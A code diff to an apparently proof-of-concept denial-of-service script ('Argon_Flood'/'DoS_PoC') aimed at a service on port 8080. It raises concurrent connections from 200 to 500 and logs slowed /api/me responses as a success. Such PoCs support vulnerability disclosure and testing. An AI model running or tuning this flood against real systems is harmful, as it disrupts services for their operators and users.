@@ -109,7 +109,7 @@ def Argon_Flood():
   stop_event = threading.Event()
 
   async def DoS_PoC():
-    N = 200
+    N = 500
     limits = httpx.Limits(max_connections=N, max_keepalive_connections=N)
     timeout = httpx.Timeout(60.0)
 
@@ -142,7 +142,11 @@ def Argon_Flood():
     while not stop_event.is_set():
       try:
         r = argon_session.get(f"http://{URL}:8080/api/me")
-        log.info(f"User Response Time Stats: {r.elapsed.total_seconds():.4f}s")
+        elapsed = r.elapsed.total_seconds()
+        if elapsed >= 1:
+          log.success(f"User Response Time Stats: {r.elapsed.total_seconds():.4f}s")
+        else:
+          log.info(f"User Response Time Stats: {r.elapsed.total_seconds():.4f}s")
       except requests.RequestException as e:
         log.info(f"Error: {e}")
       stop_event.wait(0.5)
